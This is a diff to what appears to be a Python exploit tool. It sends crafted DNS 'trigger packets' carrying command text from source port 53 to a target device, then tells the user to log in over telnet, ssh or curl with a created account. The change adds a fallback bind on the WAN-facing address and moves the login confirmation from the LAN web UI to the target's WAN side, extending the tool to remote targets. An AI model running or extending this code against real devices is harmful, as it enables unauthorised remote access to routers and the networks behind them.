@@ -2,6 +2,7 @@
 from __future__ import annotations
 
 import argparse
+import errno
 import hashlib
 import ipaddress
 import socket
@@ -234,6 +235,12 @@ def build_dns(platform: str, command_text: bytes,
     return dns, command
 
 
+def route_source_ip(target_ip: str) -> str:
+    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as probe:
+        probe.connect((target_ip, 53000))
+        return probe.getsockname()[0]
+
+
 def nonnegative_float(text: str) -> float:
     try:
         value = float(text)
@@ -332,15 +339,26 @@ def main() -> int:
             f"sha256={hashlib.sha256(dns).hexdigest()}"
         )
 
+    udp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     try:
-        udp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
         udp.bind((args.source_ip or "", 53))
     except PermissionError:
         parser.error(
             "binding UDP source port 53 requires root or CAP_NET_BIND_SERVICE"
         )
     except OSError as exc:
-        parser.error(str(exc))
+        if args.source_ip is None and exc.errno == errno.EADDRINUSE:
+            # A local DNS stub may already hold UDP/53; bind the route-selected
+            # WAN address instead of the wildcard address.
+            try:
+                fallback_ip = route_source_ip(args.target_ip)
+                udp.close()
+                udp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                udp.bind((fallback_ip, 53))
+            except OSError as fallback_exc:
+                parser.error(str(fallback_exc))
+        else:
+            parser.error(str(exc))
 
     sent_packets = 0
     expected_packets = len(payloads)
@@ -358,7 +376,7 @@ def main() -> int:
         udp.close()
 
     print(f"Send result: complete ({sent_packets}/{expected_packets} trigger packets)")
-    print("Manual confirmation: log in to the LAN Web UI at https://192.168.1.1")
+    print("Manual confirmation: log in to the WAN side at the target address with the account above.")
     print(
         f"Try logging in: telnet {args.target_ip} / "
         f"ssh {args.target_ip} / curl https://{args.target_ip}"
